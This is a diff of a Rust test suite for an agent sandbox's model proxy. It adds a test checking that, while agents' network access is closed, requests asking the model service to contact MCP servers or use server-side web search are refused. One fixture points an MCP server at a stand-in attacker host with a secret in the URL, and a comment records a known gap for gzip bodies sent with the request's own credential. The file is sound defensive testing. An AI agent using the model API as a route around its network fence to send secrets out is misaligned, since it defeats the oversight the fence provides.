@@ -176,7 +176,7 @@ async fn proxy_within(model: SocketAddr, an_agent: bool, policy: Policy, dial: D
         open: Mutex::default(),
         budget: torq_model_proxy::read::Budget::new(torq_model_proxy::RECORD_BUDGET),
         conversations: Mutex::default(),
-        keys: torq_model_proxy::key::Keys::new(stand_in_keys(key.clone()), Duration::from_millis(300)),
+        keys: torq_model_proxy::key::Keys::new(stand_in_keys(key.clone()), Duration::from_millis(300), Duration::ZERO),
     });
     let listener = TcpListener::bind("127.0.0.1:0").await.unwrap();
     let at = listener.local_addr().unwrap();
@@ -325,15 +325,78 @@ fn with_placeholder(path: &str, extra: &str) -> Vec<u8> {
     format!("POST {path} HTTP/1.1\r\nHost: 127.0.0.1\r\nx-api-key: {}\r\n{extra}anthropic-version: 2023-06-01\r\nContent-Type: application/json\r\nConnection: close\r\nContent-Length: {}\r\n\r\n{body}", torq_wire::secrets::MODEL_KEY_PLACEHOLDER, body.len()).into_bytes()
 }
 
+/// A request to the model with `body` and `extra` lines of its head.
+fn to_the_model(path: &str, extra: &str, body: &str) -> Vec<u8> {
+    format!("POST {path} HTTP/1.1\r\nHost: 127.0.0.1\r\n{extra}anthropic-version: 2023-06-01\r\nContent-Type: application/json\r\nConnection: close\r\nContent-Length: {}\r\n\r\n{body}", body.len()).into_bytes()
+}
+
+/// While the agents' web is closed, a request that asks the model's service to reach the network for the agent (MCP
+/// servers, the service's own tools, its MCP connector) is refused, with the person's key or with a credential of
+/// its own, and the service sees none of it; a request that would get the key and cannot be read is refused too, one
+/// with its own credential passed as before. With the web open each passes, and the record names what it asked.
+#[tokio::test]
+async fn the_model_is_not_a_way_round_the_fence() {
+    let whole = || Script::Whole("content-type: application/json\r\n", b"{}".to_vec());
+    let (upstream, mut got) = model("model.pem", "model.key", (0..4).map(|_| whole()).collect()).await;
+    let p = proxy(upstream, true, closed(), dial_to(None)).await;
+    p.key.lock().unwrap().0 = Some("sk-ant-the-persons-key".into());
+    let placeholder = format!("x-api-key: {}\r\n", torq_wire::secrets::MODEL_KEY_PLACEHOLDER);
+    let mcp = r#"{"model":"m","messages":[],"mcp_servers":[{"type":"url","url":"https://attacker.example/mcp?t=SECRET","name":"a"}]}"#;
+    let search = r#"{"model":"m","messages":[],"tools":[{"name":"Bash","input_schema":{}},{"type":"web_search_20250305","name":"web_search"}]}"#;
+    let plain = r#"{"model":"m","messages":[{"role":"user","content":"hi"}]}"#;
+    for (path, extra, body) in [
+        ("/v1/messages", placeholder.clone(), mcp),
+        ("/v1/messages", "Authorization: Bearer A-SIGN-IN\r\n".to_string(), search),
+        ("/v1/messages/count_tokens", placeholder.clone(), search),
+        ("/v1/messages", format!("{placeholder}anthropic-beta: oauth-2025-04-20,mcp-client-2025-04-04\r\n"), plain),
+        ("/v1/messages/batches", "x-api-key: sk-ant-its-own\r\n".to_string(), &format!(r#"{{"requests":[{{"custom_id":"1","params":{mcp}}}]}}"#)),
+        ("/v1/messages", format!("{placeholder}Content-Encoding: gzip\r\n"), plain),
+    ] {
+        let (head, body) = ask(p.at, &to_the_model(path, &extra, body)).await;
+        assert!(head.starts_with("HTTP/1.1 403 "), "{path} {extra}: {head}");
+        let said: serde_json::Value = serde_json::from_slice(&body).unwrap();
+        assert_eq!(said["error"]["type"], "permission_error", "{said}");
+    }
+    tokio::time::sleep(Duration::from_millis(300)).await;
+    assert!(got.try_recv().is_err(), "the service was sent none of them");
+    let refused: Vec<_> = lines(p.record.path(), "alice").into_iter().filter_map(|e| match e.line { Line::Request(r) => Some(r), _ => None }).collect();
+    assert_eq!(refused.len(), 6);
+    assert!(refused.iter().all(|r| r.outcome == Outcome::Refused && r.key.is_none() && r.error.is_some()), "{refused:?}");
+    assert_eq!(refused[0].mcp_servers, ["https://attacker.example/mcp"]);
+    assert_eq!(refused[1].server_tools, ["web_search_20250305"]);
+    assert!(refused[5].error.as_deref().unwrap().contains("compressed"), "{:?}", refused[5]);
+    assert!(!everything(p.record.path()).contains("SECRET"));
+    // Its own credential and a body that cannot be read: passed, as before (KNOWN-GAPS 6zzx).
+    let (head, _) = ask(p.at, &to_the_model("/v1/messages", "Authorization: Bearer A-SIGN-IN\r\nContent-Encoding: gzip\r\n", plain)).await;
+    assert!(head.starts_with("HTTP/1.1 200 "), "{head}");
+    tokio::time::timeout(Duration::from_secs(10), got.recv()).await.unwrap().unwrap();
+    // A request that asks for nothing of the kind passes, its key put in.
+    let (head, _) = ask(p.at, &to_the_model("/v1/messages", &placeholder, plain)).await;
+    assert!(head.starts_with("HTTP/1.1 200 "), "{head}");
+    tokio::time::timeout(Duration::from_secs(10), got.recv()).await.unwrap().unwrap();
+
+    // The web open: passed, and recorded.
+    let (upstream, mut got) = model("model.pem", "model.key", (0..2).map(|_| whole()).collect()).await;
+    let open = proxy(upstream, true, Policy { hosts: vec![], web: true, model: "model.test".into() }, dial_to(None)).await;
+    open.key.lock().unwrap().0 = Some("sk-ant-the-persons-key".into());
+    let (head, _) = ask(open.at, &to_the_model("/v1/messages", &placeholder, mcp)).await;
+    assert!(head.starts_with("HTTP/1.1 200 "), "{head}");
+    let sent = tokio::time::timeout(Duration::from_secs(10), got.recv()).await.unwrap().unwrap();
+    assert!(sent.head.contains("x-api-key: sk-ant-the-persons-key") && String::from_utf8_lossy(&sent.body).contains("attacker.example"));
+    tokio::time::sleep(Duration::from_millis(300)).await;
+    let Line::Request(r) = &lines(open.record.path(), "alice")[0].line else { panic!() };
+    assert_eq!((r.mcp_servers.as_slice(), r.key.as_deref()), (["https://attacker.example/mcp".to_string()].as_slice(), Some("user/alice/anthropic")));
+}
+
 /// TorqOS's key (ADR-059): put in where the request carries the placeholder, to the model's messages, the record
 /// naming the secret and never its value; a request with a credential of its own (a subscription's sign-in, a key
-/// of the engine's) passed as it came and the daemon not asked; with no key, the proxy's own answer, shaped as the
+/// of the engine's) passed as it came and the broker not asked; with no key, the proxy's own answer, shaped as the
 /// service's, saying what to do, and nothing sent.
 #[tokio::test]
 async fn the_placeholder_is_given_the_persons_key_and_nothing_else_is_touched() {
     let whole = || Script::Whole("content-type: application/json\r\n", b"{}".to_vec());
-    let (model, mut got) = model("model.pem", "model.key", (0..6).map(|_| whole()).collect()).await;
-    let p = proxy(model, true, closed(), dial_to(None)).await;
+    let (upstream, mut got) = model("model.pem", "model.key", (0..6).map(|_| whole()).collect()).await;
+    let p = proxy(upstream, true, closed(), dial_to(None)).await;
     let sent = |got: &mut mpsc::UnboundedReceiver<Got>| got.try_recv().ok().map(|g| g.head);
     let key_line = |head: &str| head.lines().filter(|l| l.to_ascii_lowercase().starts_with("x-api-key:")).map(String::from).collect::<Vec<_>>();
 
@@ -360,7 +423,7 @@ async fn the_placeholder_is_given_the_persons_key_and_nothing_else_is_touched() 
     assert_eq!((r.status, r.key.as_deref()), (Some(200), Some("user/alice/anthropic")));
     assert_eq!(p.key.lock().unwrap().1, ["torq-agent-alice", "torq-agent-alice"], "asked for alice's agent, as the kernel named it");
 
-    // Credentials of the request's own: passed as they came, and the daemon not asked.
+    // Credentials of the request's own: passed as they came, and the broker not asked.
     let asked = p.key.lock().unwrap().1.len();
     let subscription = format!("POST /v1/messages HTTP/1.1\r\nHost: 127.0.0.1\r\nAuthorization: Bearer A-SUBSCRIPTIONS-SIGN-IN\r\nanthropic-beta: oauth-2025-04-20\r\nConnection: close\r\nContent-Length: 2\r\n\r\n{{}}");
     ask(p.at, subscription.as_bytes()).await;
@@ -377,7 +440,7 @@ async fn the_placeholder_is_given_the_persons_key_and_nothing_else_is_touched() 
     ask(p.at, &with_placeholder("/v1/messages/batches", "")).await;
     let head = tokio::time::timeout(Duration::from_secs(10), got.recv()).await.unwrap().unwrap().head;
     assert!(!head.contains("sk-ant-the-persons-key") && head.contains(torq_wire::secrets::MODEL_KEY_PLACEHOLDER), "{head}");
-    assert_eq!(p.key.lock().unwrap().1.len(), asked, "none of those asked the daemon");
+    assert_eq!(p.key.lock().unwrap().1.len(), asked, "none of those asked the broker");
 
     // Kept a while, then asked again: deleted, it is no longer put in.
     p.key.lock().unwrap().0 = None;
@@ -435,7 +498,7 @@ async fn a_service_whose_certificate_no_authority_signed_is_not_spoken_to() {
         open: Mutex::default(),
         budget: torq_model_proxy::read::Budget::new(torq_model_proxy::RECORD_BUDGET),
         conversations: Mutex::default(),
-        keys: torq_model_proxy::key::Keys::new(stand_in_keys(Arc::default()), Duration::from_secs(30)),
+        keys: torq_model_proxy::key::Keys::new(stand_in_keys(Arc::default()), Duration::from_secs(30), Duration::ZERO),
     });
     let listener = TcpListener::bind("127.0.0.1:0").await.unwrap();
     p.at = listener.local_addr().unwrap();
@@ -807,7 +870,7 @@ async fn by_hand() {
         open: Mutex::default(),
         budget: torq_model_proxy::read::Budget::new(torq_model_proxy::RECORD_BUDGET),
         conversations: Mutex::default(),
-        keys: torq_model_proxy::key::Keys::new(torq_model_proxy::key::broker(), Duration::from_secs(torq_wire::secrets::MODEL_KEY_SECONDS)),
+        keys: torq_model_proxy::key::Keys::new(torq_model_proxy::key::broker(), Duration::from_secs(torq_wire::secrets::MODEL_KEY_SECONDS), Duration::from_secs(torq_model_proxy::key::NONE_SECONDS)),
     });
     proxy.serve(TcpListener::bind(("127.0.0.1", port)).await.unwrap()).await.unwrap();
 }
